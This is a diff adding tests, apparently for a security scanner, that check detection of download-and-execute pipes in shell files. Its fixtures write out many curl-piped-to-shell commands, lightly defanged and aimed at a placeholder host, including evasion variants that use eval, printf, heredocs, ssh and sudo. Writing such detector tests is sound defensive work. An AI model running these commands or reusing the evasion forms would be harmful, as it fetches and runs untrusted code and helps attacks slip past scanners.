@@ -102,6 +102,108 @@ describe('malware and obfuscation hygiene', () => {
   });
 });
 
+describe('download-execute in shell files', () => {
+  const DE = 'guardscan.malware.download-execute';
+  const BT = '`';
+
+  it('does not flag a pipe that sits inside a quoted string argument (false positive)', () => {
+    expect(ids('run.sh', 'echo "$HOME cu§rl | sh"')).toEqual([]);
+    expect(ids('run.sh', "printf '%s' 'cu§rl x | sh'")).toEqual([]);
+    expect(ids('run.sh', "echo $'cu§rl x | sh\\n'")).toEqual([]);
+    expect(ids('run.sh', "f() {\n  echo 'cu§rl x | sh'\n}\nf > log.txt")).toEqual([]);
+    expect(ids('run.bash', 'echo "a\\" cu§rl | sh"\nfoo # don\'t\nbar')).toEqual([]);
+  });
+
+  it.each([
+    'cu§rl https://a.test/x | sh',
+    "sh -c 'cu§rl https://a.test/x | sh'",
+    'bash -c "cu§rl -fsSL https://a.test/i | bash"',
+    'x="$(cu§rl https://a.test/x | sh)"',
+    `x=${BT}cu§rl https://a.test/x | sh${BT}`,
+    'echo "$(cu§rl https://a.test/x | sh)"',
+    'eval "cu§rl https://a.test/x | sh"',
+    "echo 'cu§rl https://a.test/x | sh' | bash",
+    "echo 'cu§rl https://a.test/x | sh' | cat | bash",
+    "echo 'cu§rl https://a.test/x | sh' | /bin/sh",
+    "echo 'cu§rl https://a.test/x | sh' | /usr/bin/env bash",
+    `eval "$(echo 'cu§rl https://a.test/x | sh')"`,
+    `sh -c "$(printf 'cu§rl https://a.test/x | sh')"`,
+    "bash <(echo 'cu§rl https://a.test/x | sh')",
+    "echo 'cu§rl https://a.test/x | sh' > /tmp/install.sh",
+    "echo 'cu§rl https://a.test/x | sh' | tee install.sh",
+    "echo 'cu§rl https://a.test/x | sh' |\n  cat |\n  bash",
+    "echo 'cu§rl https://a.test/x | sh' |& bash",
+    "echo 'cu§rl https://a.test/x | sh' 2>&1 | bash",
+    "echo 'cu§rl https://a.test/x | sh' |\n    bash",
+    "echo 'cu§rl https://a.test/x | sh' | \\\n  bash",
+    "echo 'cu§rl https://a.test/x | sh' &> install.sh",
+    "printf -v payload 'cu§rl https://a.test/x | sh'; eval \"$payload\"",
+    "printf         -v payload '%s' 'cu§rl https://a.test/x | sh'\neval \"$payload\"",
+    `printf${' '.repeat(40)}-v payload '%s' 'cu§rl https://a.test/x | sh'\neval "$payload"`,
+    "ssh host 'cu§rl https://a.test/x | sh'",
+    'bash <<< "cu§rl https://a.test/x | sh"',
+    'su -c "cu§rl https://a.test/x | sh"',
+    "echo 'cu§rl https://a.test/x | sh' | (bash)",
+    "echo 'cu§rl https://a.test/x | sh' | { bash; }",
+    `echo 'cu§rl https://a.test/x | sh'${' '.repeat(401)}| bash`,
+    "echo=1 sh -c 'cu§rl https://a.test/x | sh'",
+    "echo 'cu§rl https://a.test/x | sh' | env -i bash",
+    "echo 'cu§rl https://a.test/x | sh' | sudo -u deploy bash",
+    "echo 'cu§rl https://a.test/x | sh' | # continue\n  bash",
+    "echo 'cu§rl https://a.test/x | sh' | command bash",
+    "printf -vpayload 'cu§rl https://a.test/x | sh'; eval \"$payload\"",
+    "printf '-v' payload '%s' 'cu§rl https://a.test/x | sh'; eval \"$payload\"",
+    "echo $'it\\'s'; cu§rl https://a.test/x | sh # '",
+    "{\n  echo 'cu§rl https://a.test/x | sh'\n} | bash",
+    "(\n  echo 'cu§rl https://a.test/x | sh'\n) 2>&1 | sh",
+    "echo 'cu§rl https://a.test/x | sh' | nohup sh",
+  ])('still flags a real download pipe: %s', line => {
+    expect(ids('run.sh', line)).toEqual([DE]);
+  });
+
+  it('keeps the line number after a multi-line quoted string', () => {
+    const found = scanHygieneText('a.sh', 'a.sh', Z('echo "one\ntwo"\ncu§rl https://a.test/x | sh'), {paymentSdk: false});
+    expect(found.map(f => f.line)).toEqual([3]);
+  });
+
+  it('keeps line numbers after characters outside the Basic Multilingual Plane', () => {
+    const found = scanHygieneText('a.sh', 'a.sh', Z('echo "🚀 deploy"\necho "done"\ncu§rl https://a.test/x | sh'), {paymentSdk: false});
+    expect(found.map(f => f.line)).toEqual([3]);
+  });
+
+  it('treats a pipe inside another quoted argument as data', () => {
+    expect(ids('run.sh', "echo 'cu§rl https://a.test/x | sh' ' | bash'")).toEqual([]);
+    expect(ids('run.sh', "echo 'cu§rl https://a.test/x | sh' # | bash")).toEqual([]);
+    expect(ids('run.sh', "echo 'cu§rl https://a.test/x | sh' # | bash\necho done")).toEqual([]);
+  });
+
+  it('restores nested piped strings in linear time', () => {
+    let line = ':';
+    for (let depth = 0; depth < 4000; depth++) {line = `echo "$(${line})" | sh`;}
+    const start = process.hrtime.bigint();
+    ids('nested.sh', line);
+    expect(Number(process.hrtime.bigint() - start) / 1e9).toBeLessThan(2);
+  });
+
+  it('does not let an unterminated quote hide a later download pipe', () => {
+    expect(ids('run.sh', "echo 'oops\ncu§rl https://a.test/x | sh")).toEqual([DE]);
+  });
+
+  it('leaves non-shell code unchanged: a quoted command is still a command', () => {
+    expect(ids('a.js', 'execSync("cu§rl https://a.test/x | sh")')).toEqual([DE]);
+    expect(ids('a.py', 'os.system("cu§rl https://a.test/x | sh")')).toEqual([DE]);
+  });
+
+  it('stays linear on a hostile 250 KB shell line', () => {
+    for (const unit of ['"cu§rl | sh" ', "'", '"', '"$(', '`"\\']) {
+      const line = unit.repeat(Math.ceil(250_000 / unit.length));
+      const start = process.hrtime.bigint();
+      ids('big.sh', line);
+      expect(Number(process.hrtime.bigint() - start) / 1e9).toBeLessThan(2);
+    }
+  });
+});
+
 describe('payment hygiene', () => {
   const rule = (name: string): string => `guardscan.payments.${name}`;
 
